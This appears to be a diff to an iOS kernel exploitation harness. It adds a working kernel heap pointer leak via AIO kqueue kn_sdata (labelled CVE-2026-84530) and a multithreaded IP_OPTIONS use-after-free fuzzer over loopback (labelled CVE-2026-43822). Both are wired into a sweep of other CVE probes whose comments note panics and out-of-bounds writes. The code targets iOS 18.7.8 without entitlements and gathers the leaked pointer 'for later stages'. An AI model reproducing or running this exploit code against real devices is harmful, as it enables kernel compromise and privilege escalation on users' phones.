@@ -25,6 +25,7 @@
 #include <setjmp.h>
 #include <stdarg.h>
 #include <dlfcn.h>
+#include <aio.h>
 #include <mach/mach_error.h>
 #import <VideoToolbox/VideoToolbox.h>
 #import <CoreMedia/CoreMedia.h>
@@ -2157,6 +2158,220 @@ static void necp_race2_probe(void)
              it_done, add_ok, flow_ok, rm_ok, rf_ok, spam_n);
 }
 
+// ===== CVE-2026-84530: AIO kqueue kn_sdata kernel heap pointer leak =====
+// aio_read(SIGEV_KEVENT) stores the aio_workq_entry KVA in kev.data; the
+// knote keeps a copy in kn_sdata which PROC_PIDFDKQUEUE_EXTINFO returns as
+// kqext_sdata. Fixed in iOS 27 -> live on 18.7.8. Leak only (no panic) but
+// gives a kernel heap pointer for later stages.
+extern int proc_pidfdinfo(int pid, int fd, int flavor, void *buffer, int buffersize);
+#ifndef PROC_PIDFDKQUEUE_EXTINFO
+#define PROC_PIDFDKQUEUE_EXTINFO 9
+#endif
+
+struct audit_kevent_qos_s {
+    uint64_t ident;
+    int16_t  filter;
+    uint16_t flags;
+    int32_t  qos;
+    uint64_t udata;
+    uint32_t fflags;
+    uint32_t xflags;
+    int64_t  data;
+    uint64_t ext[4];
+};
+struct audit_kevent_extinfo {
+    struct audit_kevent_qos_s kqext_kev;
+    uint64_t kqext_sdata;
+    int      kqext_status;
+    int      kqext_sfflags;
+    uint64_t kqext_reserved[2];
+};
+
+static bool aio_kq_looks_kptr(uint64_t v)
+{
+    return v >= 0xffff000000000000ULL ||
+           ((v >> 56) && v > 0x0000800000000000ULL);
+}
+
+static int aio_kq_open_fifo_pair(int *read_fd, int *write_fd)
+{
+    char path[1024];
+    const char *tmp = getenv("TMPDIR");
+    if (tmp == NULL) tmp = "/tmp/";
+    snlog_line(path, sizeof(path), "%saiofifo.%d.%u", tmp, getpid(), arc4random());
+    unlink(path);
+    if (mkfifo(path, 0600) != 0) return -1;
+    int rfd = open(path, O_RDONLY | O_NONBLOCK);
+    if (rfd < 0) { unlink(path); return -1; }
+    int wfd = open(path, O_WRONLY | O_NONBLOCK);
+    if (wfd < 0) { close(rfd); unlink(path); return -1; }
+    int fl = fcntl(rfd, F_GETFL);
+    if (fl >= 0) fcntl(rfd, F_SETFL, fl & ~O_NONBLOCK);
+    unlink(path);
+    *read_fd = rfd; *write_fd = wfd;
+    return 0;
+}
+
+static void aio_kq_dump(int kq, int *hits)
+{
+    struct audit_kevent_extinfo infos[16];
+    memset(infos, 0, sizeof(infos));
+    errno = 0;
+    int ret = proc_pidfdinfo(getpid(), kq, PROC_PIDFDKQUEUE_EXTINFO,
+                             infos, (int)sizeof(infos));
+    if (ret < 0) return;
+    int count = ret;
+    int cap = (int)(sizeof(infos) / sizeof(infos[0]));
+    if (count > cap) count = cap;
+    for (int i = 0; i < count; i++) {
+        struct audit_kevent_extinfo *e = &infos[i];
+        if (aio_kq_looks_kptr(e->kqext_sdata)) {
+            log_line("[i] aiokq: KERNEL PTR sdata=0x%llx ident=0x%llx filter=%d\n",
+                   (unsigned long long)e->kqext_sdata,
+                   (unsigned long long)e->kqext_kev.ident, e->kqext_kev.filter);
+            sum_line("aiokq: leak sdata=0x%llx ident=0x%llx",
+                     (unsigned long long)e->kqext_sdata,
+                     (unsigned long long)e->kqext_kev.ident);
+            (*hits)++;
+        }
+    }
+}
+
+static void aio_kq_leak_probe(void)
+{
+    log_line("[i] aiokq: CVE-2026-84530 AIO kqueue leak probe start\n");
+    int kq = kqueue();
+    if (kq < 0) { sum_line("aiokq: kqueue errno=%d", errno); return; }
+
+    int fd = -1, wfd = -1;
+    if (aio_kq_open_fifo_pair(&fd, &wfd) != 0) {
+        sum_line("aiokq: fifo pair failed errno=%d", errno);
+        close(kq);
+        return;
+    }
+
+    size_t len = 16;
+    char *buf = calloc(1, len);
+    struct aiocb cb;
+    memset(&cb, 0, sizeof(cb));
+    cb.aio_fildes = fd;
+    cb.aio_buf = buf;
+    cb.aio_nbytes = len;
+    cb.aio_offset = 0;
+    cb.aio_sigevent.sigev_notify = SIGEV_KEVENT;
+    cb.aio_sigevent.sigev_signo = kq;
+    cb.aio_sigevent.sigev_value.sival_ptr = (void *)0x4141414142424242ULL;
+
+    // submit aio_read on a thread - it blocks until we write to the fifo
+    __block int submitted = 0;
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_DEFAULT, 0), ^{
+        submitted = aio_read(&cb);
+    });
+
+    int hits = 0;
+    for (int i = 0; i < 200; i++) {
+        aio_kq_dump(kq, &hits);
+        usleep(5000);
+        if (hits > 0 && i > 20) break;
+    }
+
+    char unblock[16];
+    memset(unblock, 'Z', sizeof(unblock));
+    write(wfd, unblock, sizeof(unblock));
+    usleep(50000);
+    aio_kq_dump(kq, &hits);
+
+    sum_line("aiokq: done hits=%d submitted=%d - kernel heap ptr leak %s",
+             hits, submitted, hits ? "GOT IT" : "none");
+    log_line("[i] aiokq: done hits=%d submitted=%d\n", hits, submitted);
+
+    close(fd); close(wfd); close(kq);
+    free(buf);
+}
+
+// ===== CVE-2026-43822 candidate: ip_input IP-option UAF fuzz =====
+// 18.7.8->18.7.10 diff: ip_input lookup arg changed from packet field
+// [x22+0xc] to register, NULL check inverted, lock pair added -> missing
+// lock/UAF on option-lookup object. Reachable via setsockopt(IP_OPTIONS) +
+// sendto(127.0.0.1) - loopback traverses ip_input options path. No entitlements.
+#include <sys/socket.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <netinet/ip.h>
+
+#define IPOPT_THREADS 8
+#define IPOPT_ITERS   60000
+
+static volatile int ipopt_stop;
+
+static const uint8_t ipopt_sets[][64] = {
+    {0x83,0x44,0x04, 127,0,0,1, 127,0,0,1, 127,0,0,1, 127,0,0,1,
+     127,0,0,1, 127,0,0,1, 127,0,0,1, 127,0,0,1, 0},   // LSRR
+    {0x89,0x44,0x04, 127,0,0,1, 127,0,0,1, 127,0,0,1, 127,0,0,1,
+     127,0,0,1, 127,0,0,1, 127,0,0,1, 127,0,0,1, 0},   // SSRR
+    {0x07,0x44,0x04, 0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,
+     0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0, 0},               // RR
+    {0x44,0x44,0x05, 0x0f, 0,0,0,0, 0,0,0,0, 0,0,0,0, 0,0,0,0,
+     0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0, 0},               // TS
+    {0x82,0x2c,0x01,0x00,0x00,0x01, 0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0, 0}, // SEC
+    {0x88,0x04,0x12,0x34, 0},                          // SID
+    {0x86,0x10,0x01,0x02,0x03,0x04,0x05,0x06,0x07,0x08,0x09,0x0a,0x0b,0x0c,0x0d,0x0e,0x0f,0x10, 0}, // commercial sec
+    {0xc2,0x20,0x01,0x01,0x00,0x00,0x01,0x02,0x03,0x04,0x05,0x06,0x07,0x08,0x09,0x0a,
+     0x0b,0x0c,0x0d,0x0e,0x0f,0x10,0x11,0x12,0x13,0x14,0x15,0x16,0x17,0x18,0x19,0x1a, 0}, // ext sec
+};
+#define NIPOPT_SETS (sizeof(ipopt_sets)/sizeof(ipopt_sets[0]))
+
+static void *ipopt_worker(void *arg)
+{
+    long tid = (long)arg;
+    int s = socket(AF_INET, SOCK_DGRAM, 0);
+    if (s < 0) return NULL;
+    int one = 1;
+    setsockopt(s, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one));
+
+    struct sockaddr_in dst;
+    memset(&dst, 0, sizeof(dst));
+    dst.sin_family = AF_INET;
+    dst.sin_port = htons(9 + (tid % 100));
+    dst.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+
+    char payload[64];
+    memset(payload, 0x41, sizeof(payload));
+
+    for (int it = 0; it < IPOPT_ITERS && !ipopt_stop; it++) {
+        int which = (it + tid) % NIPOPT_SETS;
+        uint8_t opt[64];
+        memcpy(opt, ipopt_sets[which], sizeof(opt));
+        if ((it & 0x3f) == 0) opt[2] = (uint8_t)(4 + (it % 40));
+        if ((it & 0x7f) == 0)
+            for (int k = 8; k < 40; k++) opt[k] = (uint8_t)(it * 31 + k);
+        socklen_t ol = (socklen_t)(8 + (it % 32));
+        setsockopt(s, IPPROTO_IP, IP_OPTIONS, opt, ol);
+        sendto(s, payload, sizeof(payload), 0,
+               (struct sockaddr *)&dst, sizeof(dst));
+        if ((it & 0xff) == 0) {
+            char rb[256];
+            recv(s, rb, sizeof(rb), MSG_DONTWAIT);
+        }
+    }
+    close(s);
+    return NULL;
+}
+
+static void ipopt_uaf_probe(void)
+{
+    log_line("[i] ipopt: CVE-2026-43822 IP_OPTIONS UAF fuzz start\n");
+    pthread_t th[IPOPT_THREADS];
+    for (long i = 0; i < IPOPT_THREADS; i++)
+        pthread_create(&th[i], NULL, ipopt_worker, (void *)i);
+    for (int i = 0; i < IPOPT_THREADS; i++)
+        pthread_join(th[i], NULL);
+    ipopt_stop = 0;
+    sum_line("ipopt: IP_OPTIONS UAF fuzz done %d threads x %d iters - PANIC=hit",
+             IPOPT_THREADS, IPOPT_ITERS);
+    log_line("[i] ipopt: done\n");
+}
+
 // ===== CVE-2026-64747 AppleAVE2UserClient direct IOKit probe =====
 // Wire format RE'd from macOS kext 905.40.1 (github.com/eddinos2/CVE-2026-64747).
 // iOS 18.7.8 kext = 803.73.1 (from kernelcache Info.plist). Selector table may
@@ -2796,8 +3011,10 @@ static void ane_prewire_probe(void)
         // keystore_probe dropped - sel0/1 are ping selectors, dead end
         // ave_recon dropped - VT clamps dims before kernel, 64747 unreachable via VT
         SWEEP_PHASE(iosurface_accel_recon); // 64760 IOSurfaceAccelerator kernel state leak
+        SWEEP_PHASE(aio_kq_leak_probe);  // 84530 AIO kqueue kn_sdata kernel heap ptr leak
         SWEEP_PHASE(jpeg_uaf_probe);    // 43816 async+close UAF - BEFORE fuzz wedges queue
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
+        SWEEP_PHASE(ipopt_uaf_probe);    // 43822 ip_input IP_OPTIONS UAF fuzz - may panic
         SWEEP_PHASE(ave2uc_probe);      // 64747 AppleAVE2 LRB 32-bit overflow - BEFORE necp
         SWEEP_PHASE(ane_prewire_probe); // 43748 H11ANEIn prewire OOB heap write - may panic
         SWEEP_PHASE(necp_uaf_probe);    // 43778 NECP flow_registration dual-free race
